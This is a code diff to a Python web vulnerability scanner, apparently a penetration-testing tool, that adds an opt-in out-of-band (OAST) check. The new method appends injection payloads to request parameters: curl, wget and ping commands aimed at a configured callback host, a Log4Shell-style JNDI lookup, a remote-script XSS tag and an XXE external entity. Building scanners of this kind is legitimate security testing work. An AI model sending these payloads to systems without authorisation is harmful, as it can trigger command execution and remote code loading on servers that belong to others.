@@ -104,6 +104,7 @@ class ActiveScanWorker(QThread):
             "ssti": self.config.get("ssti", True),
             "redirect": self.config.get("redirect", True),
             "crlf": self.config.get("crlf", True),
+            "oast": self.config.get("oast", False),
         }
 
     def cancel(self):
@@ -168,6 +169,8 @@ class ActiveScanWorker(QThread):
                     done = self._scan_redirect(parsed, name, value, location, baseline, done, total)
                 if self.checks["crlf"]:
                     done = self._scan_crlf(parsed, name, value, location, baseline, done, total)
+                if self.checks["oast"]:
+                    done = self._scan_oast(parsed, name, value, location, baseline, done, total)
 
             self.signals.log.emit(f"\n{'═'*40}")
             self.signals.log.emit(f"[✓] Scan complete — {len(self.findings)} vulnerabilities found")
@@ -465,4 +468,37 @@ class ActiveScanWorker(QThread):
                     "Strip or encode CR/LF characters from user input used in HTTP headers."
                 )
                 return done
+        return done
+
+    # ─────────── OAST ───────────
+
+    def _scan_oast(self, parsed, name, value, loc, baseline, done, total):
+        url = parsed["url"]
+        oast_url = self.config.get("oast_url", "").strip()
+        if not oast_url:
+            return done
+
+        oast_host = oast_url.replace("https://", "").replace("http://", "").strip("/")
+        if not oast_host:
+            return done
+
+        payloads = [
+            f"http://{oast_host}",
+            f"curl http://{oast_host}",
+            f"wget http://{oast_host}",
+            f"ping -c 1 {oast_host}",
+            f"${{jndi:ldap://{oast_host}/a}}",
+            f"\"><script src=http://{oast_host}/xss></script>",
+            f"<!DOCTYPE root [<!ENTITY % remote SYSTEM \"http://{oast_host}/xxe\"> %remote;]>"
+        ]
+
+        for payload in payloads:
+            if self._cancelled: return done
+            self._send_payload(parsed, name, value + payload, loc)
+            done = self._tick(done, total)
+            
+            # Since it's OAST, we don't expect a synchronous reflection in the response.
+            # We just log it.
+            self.signals.log.emit(f"  [OAST] Sent out-of-band payload to {oast_host} via {name}")
+            
         return done
